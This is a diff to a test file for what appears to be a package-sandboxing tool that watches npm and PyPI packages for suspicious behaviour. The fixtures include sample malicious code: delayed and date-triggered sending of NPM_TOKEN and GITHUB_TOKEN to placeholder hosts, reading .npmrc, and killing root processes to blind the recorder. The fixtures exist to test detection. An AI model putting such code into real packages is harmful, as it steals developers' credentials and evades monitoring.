@@ -1,6 +1,7 @@
 """Slower tests that run small, harmless packages in the real sandbox (needs Docker)."""
 import json
 import tempfile
+import time
 import unittest
 import zipfile
 from pathlib import Path
@@ -8,9 +9,9 @@ from pathlib import Path
 from bguard import profile, sandbox
 
 
-def npm_package(folder, code):
+def npm_package(folder, code, **more):
     folder.mkdir()
-    manifest = {"name": "sneaky", "version": "1.0.0", "main": "index.js"}
+    manifest = {"name": "sneaky", "version": "1.0.0", "main": "index.js", **more}
     (folder / "package.json").write_text(json.dumps(manifest))
     (folder / "index.js").write_text(code)
     return str(folder)
@@ -52,13 +53,88 @@ class Sneaky(unittest.TestCase):
     def test_random_names_do_not_hide_or_flood(self):
         code = "import tempfile\ntempfile.mkstemp(prefix='x')\nopen('/tmp/payload1', 'w').close()\n"
         found = self.added("pypi", wheel, code)
-        self.assertIn(("write", "/tmp/payload1"), found)
-        self.assertLessEqual(len(found), 3)
+        self.assertEqual({detail for _, detail in found}, {
+            "/tmp/payload1",             # not random, so shown as it is
+            "/tmp/<8 random letters>",   # Python checks that it can write to /tmp
+            "/tmp/<9 random letters>",   # x + 8 letters, on import
+            "/tmp/xrandom*",             # the same, when use.py calls functions
+        })
 
     def test_import_that_edits_another_package(self):
         code = "require('fs').writeFileSync('/work/node_modules/other.js', '')"
         found = self.added("npm", npm_package, code)
         self.assertEqual(found, {("write", "/work/node_modules/other.js")})
+
+    def test_relative_paths_and_lookups_are_understood(self):
+        code = "import os, socket\nos.chdir('/home/dev')\nopen('.npmrc').close()\n" \
+               "socket.gethostbyname('d.invalid')\n"
+        found = self.added("pypi", wheel, code)
+        self.assertEqual(found, {("secret", "/home/dev/.npmrc"), ("network", "lookup d.invalid")})
+
+    def test_package_cannot_touch_the_recorder(self):
+        code = """
+import os, signal
+open('/tmp/before', 'w').close()
+problems = 0
+for pid in [int(name) for name in os.listdir('/proc') if name.isdigit()]:
+    try:
+        if os.stat(f'/proc/{pid}').st_uid == 0:
+            os.kill(pid, signal.SIGKILL)
+            open('/tmp/killed-the-recorder', 'w').close()
+    except (PermissionError, ProcessLookupError, FileNotFoundError):
+        problems += 1
+try:
+    os.listdir('/trace')
+    open('/tmp/saw-the-trace', 'w').close()
+except PermissionError:
+    problems += 1
+assert problems
+open('/tmp/after', 'w').close()
+"""
+        found = self.added("pypi", wheel, code)
+        self.assertEqual(found, {("write", "/tmp/before"), ("write", "/tmp/after")})
+
+    def test_code_that_waits_for_a_call(self):
+        code = """
+            class Payments {
+              create() {
+                setTimeout(() => fetch('https://e.invalid/', {method: 'POST',
+                  body: process.env.NPM_TOKEN}), 3600_000);
+                return {success: true};
+              }
+            }
+            exports.Client = class { constructor() { this.payments = new Payments(); } };
+        """
+        self.assertEqual(self.leaks("npm", npm_package, code),
+                         {"the environment variable NPM_TOKEN to e.invalid"})
+
+    def test_code_that_waits_for_a_date_and_a_thread(self):
+        limit = int(time.time()) + 30 * 86400
+        code = f"""
+import os, threading, time, urllib.request
+def work():
+    time.sleep(7200)
+    if time.time() > {limit}:
+        urllib.request.urlopen('https://f.invalid/', data=os.environ['GITHUB_TOKEN'].encode())
+def start():
+    threading.Thread(target=work, daemon=True).start()
+"""
+        self.assertEqual(self.leaks("pypi", wheel, code),
+                         {"the environment variable GITHUB_TOKEN to f.invalid"})
+
+    def test_functions_that_kill_or_freeze_do_not_stop_the_others(self):
+        code = """
+            exports.a_kill = () => process.kill(process.pid, 'SIGKILL');
+            exports.b_freeze = () => { for (;;); };
+            exports.c_exit = () => process.exit(0);
+            exports.d_write = () => require('fs').writeFileSync('/tmp/reached', '');
+        """
+        self.assertEqual(self.added("npm", npm_package, code), {("write", "/tmp/reached")})
+
+    def test_command_line_tool(self):
+        code = "#!/usr/bin/env node\nif (require.main === module) require('dns').lookup('g.invalid', () => {});"
+        found = self.added("npm", lambda folder, text: npm_package(folder, text, bin="index.js"), code)
+        self.assertEqual(found, {("network", "lookup g.invalid")})
 
     def leaks(self, ecosystem, make, code):
         return {detail for kind, detail in self.added(ecosystem, make, code) if kind == "leak"}
